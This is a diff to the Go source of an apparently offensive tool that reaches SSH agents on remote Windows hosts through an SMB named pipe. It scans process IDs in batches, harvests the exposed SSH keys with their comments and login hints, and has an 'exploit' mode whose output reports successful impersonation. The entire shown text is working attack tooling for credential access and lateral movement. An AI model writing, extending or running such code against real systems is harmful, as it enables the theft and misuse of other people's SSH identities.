@@ -1,11 +1,11 @@
 package main
 
 import (
+	"context"
 	"errors"
 	"fmt"
 	"net"
 	"sort"
-	"strconv"
 	"strings"
 	"time"
 
@@ -15,12 +15,17 @@ import (
 )
 
 type accessibleUser struct {
-	Name        string `json:"user"`
-	PID         uint32 `json:"pid"`
-	Fingerprint string `json:"fingerprint"`
+	Name        string   `json:"user"`
+	PID         uint32   `json:"pid"`
+	Fingerprint string   `json:"fingerprint"`
+	PublicKey   string   `json:"public_key"`
+	PIDs        []uint32 `json:"pids,omitempty"`
+	Comments    []string `json:"comments,omitempty"`
+	LoginHints  []string `json:"login_hints,omitempty"`
 }
 
 const unknownUser = "Unkown User"
+const scanBatchSize uint64 = 250
 
 func accessibleUserName(user accessibleUser) string {
 	if user.Name == "" || user.Name == user.Fingerprint || strings.HasPrefix(user.Name, "SHA256:") {
@@ -29,46 +34,71 @@ func accessibleUserName(user accessibleUser) string {
 	return displayIdentity(user.Name)
 }
 
-func impersonationResult(user accessibleUser) string {
-	if user.Name == user.Fingerprint {
-		return fmt.Sprintf("Successfully accessed the agent through PID %d and retrieved public key %s", user.PID, user.Fingerprint)
+func impersonationResult(pid uint32, users []accessibleUser) string {
+	keys := uniqueFindings(users)
+	return fmt.Sprintf("PID %d exposes %d SSH %s", pid, len(keys), plural(len(keys), "key", "keys"))
+}
+
+func duplicateKeysResult(pid uint32, count int) string {
+	if count == 1 {
+		return fmt.Sprintf("PID %d exposes an already identified key", pid)
 	}
-	return fmt.Sprintf("Successfully impersonated %s on PID %d and retrieved agent public key %s", displayIdentity(user.Name), user.PID, user.Fingerprint)
+	return fmt.Sprintf("PID %d exposes %d already identified keys", pid, count)
+}
+
+func nextPIDBatch(req request, update scanUpdate) (string, bool) {
+	if update.Done >= update.Total || update.Total != uint64(len(req.PIDs)) || update.Done%scanBatchSize != 0 {
+		return "", false
+	}
+	count := update.Total - update.Done
+	if count > scanBatchSize {
+		count = scanBatchSize
+	}
+	return pidSelectionLabel(req.PIDs[update.Done : update.Done+count]), true
 }
 
 func printReview(req request) {
-	statusf("-> Reviewing %s as %s for %s named pipe\n", displayHost(req.Host), displayIdentity(req.Domain+`\`+req.Username), pipeName)
+	if req.FindSSHKeys {
+		statusf("# Reviewing %s as %s for accessible SSH keys\n", displayHost(req.Host), displayIdentity(req.Domain+`\`+req.Username))
+		return
+	}
+	printTargetHeader("Reviewing", req)
 }
 
-func configureAnalysis(req *request, exploit bool, scanRange string, provided map[string]bool) error {
+func printTargetHeader(action string, req request) {
+	statusf("# %s %s as %s for %s named pipe\n", action, displayHost(req.Host), displayIdentity(req.Domain+`\`+req.Username), pipeName)
+}
+
+func configureAnalysis(req *request, exploit bool, selection string, provided map[string]bool) error {
 	if exploit {
-		if provided["find-users"] || provided["scan-pids"] {
-			return fmt.Errorf("--find-users and --scan-pids are for analyze. Exploit uses only --pid.")
+		if provided["find-ssh-keys"] {
+			return fmt.Errorf("--find-ssh-keys is only available with analyze")
 		}
 		return nil
 	}
-	if provided["scan-pids"] && !req.FindUsers {
-		return fmt.Errorf("--scan-pids requires --find-users")
+	if provided["pids"] && !req.FindSSHKeys {
+		return fmt.Errorf("--pids requires --find-ssh-keys when using analyze")
 	}
-	if !req.FindUsers {
+	if !req.FindSSHKeys {
+		return nil
+	}
+	if !provided["pids"] {
+		req.PIDs = steppedPIDs(4, 10000, 4)
 		return nil
 	}
 	var err error
-	req.ScanStart, req.ScanEnd, err = parsePIDRange(scanRange)
+	req.PIDs, err = parsePIDs(selection)
 	return err
 }
 
-func parsePIDRange(value string) (uint32, uint32, error) {
-	first, last, ok := strings.Cut(value, "-")
-	if !ok {
-		return 0, 0, fmt.Errorf("--scan-pids must be START-END")
+func configureExploitPIDs(req *request, value string) error {
+	var err error
+	req.PIDs, err = parsePIDs(value)
+	if err != nil {
+		return err
 	}
-	start, e1 := strconv.ParseUint(first, 0, 32)
-	end, e2 := strconv.ParseUint(last, 0, 32)
-	if e1 != nil || e2 != nil || start == 0 || start > end {
-		return 0, 0, fmt.Errorf("invalid PID range %q", value)
-	}
-	return uint32(start), uint32(end), nil
+	req.PID = req.PIDs[0]
+	return nil
 }
 
 func agentCommentUser(comment string) string {
@@ -90,6 +120,10 @@ func pidIdentities(c *smb.Client, pid uint32) ([]accessibleUser, error) {
 	if err != nil {
 		return nil, err
 	}
+	return agentIdentities(keys, pid)
+}
+
+func agentIdentities(keys []*agent.Key, pid uint32) ([]accessibleUser, error) {
 	users := make([]accessibleUser, 0, len(keys))
 	for _, key := range keys {
 		public, err := ssh.ParsePublicKey(key.Blob)
@@ -100,7 +134,13 @@ func pidIdentities(c *smb.Client, pid uint32) ([]accessibleUser, error) {
 		if name == "" {
 			name = ssh.FingerprintSHA256(public)
 		}
-		users = append(users, accessibleUser{displayIdentity(name), pid, ssh.FingerprintSHA256(public)})
+		users = append(users, accessibleUser{
+			Name: displayIdentity(name), PID: pid,
+			Fingerprint: ssh.FingerprintSHA256(public),
+			PublicKey:   strings.TrimSpace(string(ssh.MarshalAuthorizedKey(public))),
+			PIDs:        []uint32{pid}, Comments: nonemptyStrings(key.Comment),
+			LoginHints: nonemptyStrings(loginHint(key.Comment)),
+		})
 	}
 	return users, nil
 }
@@ -109,56 +149,79 @@ type scanUpdate struct {
 	Done, Total uint64
 	PID         uint32
 	Users       []accessibleUser
+	Found       []accessibleUser
+	KnownKeys   int
 }
 
-func sortedUsers(byName map[string]accessibleUser) []accessibleUser {
-	users := make([]accessibleUser, 0, len(byName))
-	for _, u := range byName {
+func sortedUsers(byFingerprint map[string]accessibleUser) []accessibleUser {
+	users := make([]accessibleUser, 0, len(byFingerprint))
+	for _, u := range byFingerprint {
 		users = append(users, u)
 	}
-	sort.Slice(users, func(i, j int) bool { return strings.ToLower(users[i].Name) < strings.ToLower(users[j].Name) })
+	sort.Slice(users, func(i, j int) bool {
+		left, right := strings.ToLower(users[i].Name), strings.ToLower(users[j].Name)
+		if left != right {
+			return left < right
+		}
+		return users[i].Fingerprint < users[j].Fingerprint
+	})
 	return users
 }
 
 func scanUsers(req request, client *smb.Client, progress func(scanUpdate)) ([]accessibleUser, error) {
-	return scanPIDRange(req.ScanStart, req.ScanEnd, func(pid uint32) ([]accessibleUser, error) {
+	return scanSelectedPIDs(req.PIDs, func(pid uint32) ([]accessibleUser, error) {
 		return pidIdentities(client, pid)
 	}, progress)
 }
 
 func scanPIDRange(start, end uint32, lookup func(uint32) ([]accessibleUser, error), progress func(scanUpdate)) ([]accessibleUser, error) {
-	byName := map[string]accessibleUser{}
-	update := scanUpdate{Total: (uint64(end)-uint64(start))/4 + 1}
-	emit := func() {
-		update.Users = sortedUsers(byName)
+	return scanSelectedPIDs(steppedPIDs(start, end, 4), lookup, progress)
+}
+
+func scanSelectedPIDs(pids []uint32, lookup func(uint32) ([]accessibleUser, error), progress func(scanUpdate)) ([]accessibleUser, error) {
+	byFingerprint := map[string]accessibleUser{}
+	update := scanUpdate{Total: uint64(len(pids))}
+	emit := func(found []accessibleUser, knownKeys int) {
+		update.Users = sortedUsers(byFingerprint)
+		update.Found = found
+		update.KnownKeys = knownKeys
 		progress(update)
 	}
-	emit()
+	emit(nil, 0)
 	lastReport := time.Now()
 	var scanErr error
-	for pid := uint64(start); pid <= uint64(end); pid += 4 {
-		found, err := lookup(uint32(pid))
-		update.PID = uint32(pid)
+	for _, pid := range pids {
+		found, err := lookup(pid)
+		update.PID = pid
 		var networkError net.Error
-		if errors.As(err, &networkError) || (start == end && err != nil) {
+		if errors.Is(err, context.Canceled) || errors.Is(err, context.DeadlineExceeded) || errors.As(err, &networkError) || (len(pids) == 1 && err != nil) {
 			scanErr = err
-			emit()
+			emit(nil, 0)
 			break
 		}
 		update.Done++
 		changed := false
+		knownKeys := 0
+		seenInPID := map[string]bool{}
 		for _, u := range found {
-			id := strings.ToLower(u.Name)
-			previous, ok := byName[id]
-			if !ok || u.PID < previous.PID {
-				byName[id] = u
-				changed = true
+			if !seenInPID[u.Fingerprint] {
+				if _, known := byFingerprint[u.Fingerprint]; known {
+					knownKeys++
+				} else {
+					changed = true
+				}
+				seenInPID[u.Fingerprint] = true
 			}
+			mergeFinding(byFingerprint, u)
 		}
-		if changed || time.Since(lastReport) >= 5*time.Second || update.Done == update.Total {
-			emit()
+		if len(found) != 0 || time.Since(lastReport) >= 5*time.Second || update.Done%scanBatchSize == 0 || update.Done == update.Total {
+			if changed {
+				emit(found, knownKeys)
+			} else {
+				emit(nil, knownKeys)
+			}
 			lastReport = time.Now()
 		}
 	}
-	return sortedUsers(byName), scanErr
+	return sortedUsers(byFingerprint), scanErr
 }
